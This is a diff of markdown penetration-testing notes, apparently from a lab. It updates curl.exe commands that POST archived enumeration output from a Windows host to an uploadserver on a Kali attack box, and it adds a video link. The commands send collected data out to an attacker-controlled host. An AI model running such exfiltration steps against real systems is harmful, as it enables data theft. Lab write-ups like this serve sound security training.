@@ -394,10 +394,14 @@ uploadserver 8080
 ```
 On Windows POST the fiels using Powershell: 
 ```
-curl.exe -X POST http://10.0.17.39:8080/upload -F "files=@C:\temp\archives\enum_out.tar.gz"
-curl.exe -X POST http://10.0.17.39:8080/upload -F "files=@C:\temp\archives\enum_out_7z.zip"
-curl.exe -X POST http://10.0.17.39:8080/upload -F "files=@C:\temp\archives\enum_output_pscompress.zip"
+curl.exe -X POST http://10.0.17.41:8080/upload -F "files=@C:\temp\archives\enum_out.tar.gz"
+curl.exe -X POST http://10.0.17.41:8080/upload -F "files=@C:\temp\archives\enum_out_7z.zip"
+curl.exe -X POST http://10.0.17.41:8080/upload -F "files=@C:\temp\archives\enum_out_pscompress.zip"
 curl.exe -X POST http://10.0.17.39:8080/upload -F "files=@C:\temp\archives\enum_output.cab"
 ```
 
 Then on our Kali box verify that all the files land in the proper directory where you launched uploadserver from (Desktop)
+
+---
+
+[video](https://drive.google.com/file/d/1WOR4jzeDN2G3X3pWX0UopppXzUPLsSSR/view?usp=drive_link)
